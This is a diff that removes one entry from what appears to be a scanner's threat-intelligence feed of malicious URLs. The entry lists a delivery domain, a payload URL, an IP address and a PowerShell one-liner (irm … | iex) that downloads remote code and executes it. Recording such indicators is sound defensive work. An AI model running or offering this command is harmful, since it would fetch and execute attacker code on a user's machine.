@@ -9793,24 +9793,5 @@
     ],
     "ReportId": "cmx1axp5l09zu0omlgg924jx0",
     "ScannedAt": "2026-11-29T03:51:01.577000+00:00"
-  },
-  {
-    "UrlDomain": "technology-links.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "IP": [
-      "101.50.107.196"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "ReportId": "cmx19np7909le0omlvh9m4rbm",
-    "ScannedAt": "2026-11-29T03:15:15.477000+00:00"
   }
 ]
